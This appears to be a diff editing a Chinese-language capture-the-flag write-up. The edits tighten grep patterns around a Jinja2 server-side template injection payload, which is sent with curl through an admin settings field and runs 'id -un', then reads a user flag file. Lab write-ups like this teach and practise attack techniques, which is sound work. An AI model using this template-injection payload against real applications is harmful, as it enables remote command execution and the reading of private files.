@@ -166,8 +166,8 @@ $ curl -sS -b admin-cookies.txt \
   --data-urlencode "name={{ cycler.__init__.__globals__.os.popen('id -un').read() }}" \
   "$ADMIN_URL/settings" -o /dev/null
 
-$ curl -sS -b admin-cookies.txt "$ADMIN_URL/settings" | grep -o 'value="augustus[^"]*'
-value="augustus
+$ curl -sS -b admin-cookies.txt "$ADMIN_URL/settings" | grep -Eo 'value="augustus[^"]*"'
+value="augustus"
 ~~~
 
 命令实际以 `augustus` 身份运行。当前 Docker 镜像以这个非特权用户启动 Gunicorn；因此模板命令继承的是 Web 服务进程的身份，而不是容器 Root。
@@ -179,7 +179,7 @@ $ curl -sS -b admin-cookies.txt \
   --data-urlencode "name={{ cycler.__init__.__globals__.os.popen('cat /home/augustus/user.txt').read() }}" \
   "$ADMIN_URL/settings" -o /dev/null
 
-$ curl -sS -b admin-cookies.txt "$ADMIN_URL/settings" | grep -o 'value="TTP{[a-z2-7]*}"'
+$ curl -sS -b admin-cookies.txt "$ADMIN_URL/settings" | grep -Eo 'value="TTP\{[a-z2-7]{16}\}"'
 ~~~
 
 将返回的完整 TTP Flag 提交到平台即可完成本题。
